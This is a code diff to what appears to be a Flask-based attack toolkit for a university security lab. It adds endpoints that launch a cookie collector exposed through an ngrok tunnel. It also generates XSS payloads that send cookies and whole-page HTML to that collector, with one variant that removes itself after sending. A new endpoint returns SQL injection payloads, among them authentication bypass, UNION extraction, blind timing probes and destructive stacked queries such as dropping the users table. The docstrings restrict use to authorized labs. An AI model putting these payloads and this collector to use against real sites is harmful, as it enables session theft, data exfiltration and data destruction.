@@ -79,20 +79,15 @@ def register(app):
         n = int(request.args.get("tail", 200))
         return jsonify(lines=lines[-n:], total=len(lines), path=config.LOOT_LOG)
 
-    @app.post("/api/exfil/ngrok/start")
-    def ngrok_start():
-        b = request.get_json(force=True, silent=True) or {}
-        port = int(b.get("port", config.COLLECTOR_PORT))
-        existing = jobs.find_running("ngrok")
-        if existing:
-            job_id = existing["id"]
-        else:
-            job_id = jobs.start("ngrok", ["ngrok", "http", str(port)], target=f"localhost:{port}",
-                                meta={"port": port})
-        # read public URL from ngrok's local API (give it a moment)
+    def _start_ngrok(port):
+        """Start (or reuse) an ngrok job on a port and return (job_id, public_url)."""
+        import json
         import time as _t
+        existing = jobs.find_running("ngrok")
+        job_id = existing["id"] if existing else jobs.start(
+            "ngrok", ["ngrok", "http", str(port)], target=f"localhost:{port}", meta={"port": port})
         url = None
-        for _ in range(10):
+        for _ in range(12):
             try:
                 tunnels = requests.get(config.NGROK_API, timeout=2).json().get("tunnels", [])
                 if tunnels:
@@ -102,13 +97,37 @@ def register(app):
                 pass
             _t.sleep(0.5)
         if url:
-            import json
             row = db.query_one("SELECT meta_json FROM jobs WHERE id=?", (job_id,))
             meta = json.loads(row["meta_json"] or "{}")
             meta["public_url"] = url
             db.update("jobs", job_id, meta_json=db.j(meta))
             L.log("ngrok", f"tunnel up: {url} -> localhost:{port}", job_id=job_id)
-        return jsonify(job_id=job_id, public_url=url, port=port)
+        return job_id, url
+
+    @app.post("/api/exfil/launch")
+    def launch():
+        """One button: start the collector (app mode) AND an ngrok tunnel to it."""
+        coll = _start_app_mode("collector")
+        ng_job, url = _start_ngrok(config.COLLECTOR_PORT)
+        L.log("info", f"launched collector + tunnel: {url}")
+        return jsonify(collector=coll, ngrok_job=ng_job, public_url=url, port=config.COLLECTOR_PORT)
+
+    @app.post("/api/exfil/shutdown")
+    def shutdown():
+        """Stop the ngrok tunnel and the app-mode collector together."""
+        stopped = []
+        for kind in ("ngrok", "collector"):
+            row = jobs.find_running(kind)
+            if row:
+                jobs.stop(row["id"])
+                stopped.append(kind)
+        return jsonify(stopped=stopped)
+
+    @app.post("/api/exfil/ngrok/start")
+    def ngrok_start():
+        b = request.get_json(force=True, silent=True) or {}
+        job_id, url = _start_ngrok(int(b.get("port", config.COLLECTOR_PORT)))
+        return jsonify(job_id=job_id, public_url=url)
 
     @app.post("/api/exfil/ngrok/stop")
     def ngrok_stop():
@@ -117,19 +136,82 @@ def register(app):
             return jsonify(stopped=False, note="no ngrok job running")
         return jsonify(jobs.stop(row["id"]))
 
+    @app.get("/api/exfil/status")
+    def exfil_status():
+        """Combined collector + tunnel status (for the one-button card)."""
+        import json
+        coll = jobs.find_running("collector")
+        ng = jobs.find_running("ngrok")
+        url = None
+        if ng:
+            url = json.loads(ng["meta_json"] or "{}").get("public_url")
+        return jsonify(collector=({"job_id": coll["id"], "pid": coll["pid"]} if coll else None),
+                       ngrok=({"job_id": ng["id"]} if ng else None), public_url=url)
+
     @app.post("/api/exfil/payload")
     def payload():
-        """Build an XSS cookie-exfil payload pointing at the collector URL.
-        For authorized lab use against the class snackoverflow target only."""
+        """Build an XSS payload. For authorized CSCI 3403 lab use only."""
         b = request.get_json(force=True, silent=True) or {}
         base = (b.get("collector_url") or f"http://localhost:{config.COLLECTOR_PORT}").rstrip("/")
-        kind = b.get("kind", "img")
-        if kind == "img":
-            snippet = f"<img src=x onerror=\"this.src='{base}/?c='+encodeURIComponent(document.cookie)\">"
-        elif kind == "fetch":
-            snippet = f"<script>fetch('{base}/?c='+encodeURIComponent(document.cookie))</script>"
-        else:
-            snippet = f"<script>new Image().src='{base}/?c='+encodeURIComponent(document.cookie)</script>"
-        L.log("info", f"built {kind} exfil payload -> {base}")
+        kind = b.get("kind", "cookie_fetch")
+        page = b.get("page") or "/account"
+        hdr = "{'ngrok-skip-browser-warning':'1'}"  # bypass ngrok's interstitial on free tunnels
+
+        templates = {
+            # --- cookie exfil ---
+            "cookie_fetch":
+                f"<img src=x onerror=\"fetch('{base}/c?d='+encodeURIComponent(document.cookie),{{headers:{hdr}}})\">",
+            "cookie_img":
+                f"<img src=x onerror=\"this.src='{base}/?c='+encodeURIComponent(document.cookie)\">",
+            "cookie_script":
+                f"<script>fetch('{base}/c?d='+encodeURIComponent(document.cookie),{{headers:{hdr}}})</script>",
+            "cookie_image_obj":
+                f"<script>new Image().src='{base}/?c='+encodeURIComponent(document.cookie)</script>",
+            # --- full-page DOM exfil ---
+            "dom_current":
+                f"<img src=x onerror=\"fetch('{base}/p',{{method:'POST',headers:{hdr},body:document.documentElement.outerHTML}})\">",
+            "dom_innerhtml":
+                f"<script>new Image().src='{base}/'+encodeURIComponent(document.documentElement.innerHTML)</script>",
+            "dom_other_page":
+                f"<img src=x onerror=\"fetch('{page}').then(r=>r.text()).then(h=>fetch('{base}/p',{{method:'POST',headers:{hdr},body:h}}))\">",
+            # --- both cookie + DOM, then self-remove ---
+            "double_trouble":
+                (f"<img src=x onerror=\"fetch('{base}/c?d='+encodeURIComponent(document.cookie),{{headers:{hdr}}}); "
+                 f"fetch('{base}/p',{{method:'POST',headers:{hdr},body:document.documentElement.outerHTML}}); this.remove()\">"),
+            # --- proof-of-concept (no exfil) ---
+            "alert":
+                "<img src=1 onerror=alert(1)>",
+            "js_href":
+                "href=\"javascript:void(0)\" onclick=\"try { runMissingFunction(); } catch(err) { alert('Error: ' + err.message); }\"",
+        }
+        snippet = templates.get(kind, templates["cookie_fetch"])
+        L.log("info", f"built XSS payload '{kind}' -> {base}")
         return jsonify(payload=snippet, collector_url=base, kind=kind,
                        note="Authorized CSCI 3403 lab use only.")
+
+    @app.post("/api/exfil/sqli")
+    def sqli():
+        """Build a SQL-injection test payload. Authorized testing only."""
+        b = request.get_json(force=True, silent=True) or {}
+        kind = b.get("kind", "auth_bypass")
+        cols = max(1, min(int(b.get("columns", 3) or 3), 20))
+        union_cols = ",".join(["NULL"] * cols)
+        union_marked = ",".join([f"'{i + 1}'" for i in range(cols)])
+
+        payloads = {
+            "auth_bypass": ["' OR '1'='1", "' OR '1'='1' -- ", "admin' -- ", "' OR 1=1 -- ", "') OR ('1'='1"],
+            "union_probe": [f"' UNION SELECT {union_cols} -- ", f"' ORDER BY {cols} -- "],
+            "union_marked": [f"' UNION SELECT {union_marked} -- "],
+            "union_db": [f"' UNION SELECT {union_cols.replace('NULL', 'version()', 1)} -- ",
+                         "' UNION SELECT table_name,NULL FROM information_schema.tables -- "],
+            "error_based": ["' AND 1=CONVERT(int,@@version) -- ",
+                            "' AND extractvalue(1,concat(0x7e,version())) -- "],
+            "boolean_blind": ["' AND 1=1 -- ", "' AND 1=2 -- ", "' AND SUBSTRING(version(),1,1)='5' -- "],
+            "time_blind": ["' OR SLEEP(5) -- ", "'; WAITFOR DELAY '0:0:5' -- ",
+                           "' AND (SELECT 1 FROM pg_sleep(5)) -- "],
+            "stacked": ["'; DROP TABLE users -- ", "'; UPDATE users SET admin=1 -- "],
+        }
+        items = payloads.get(kind, payloads["auth_bypass"])
+        L.log("info", f"built SQLi payload set '{kind}' ({len(items)} variants)")
+        return jsonify(kind=kind, columns=cols, payloads=items,
+                       note="Authorized testing only — stacked queries can be destructive.")
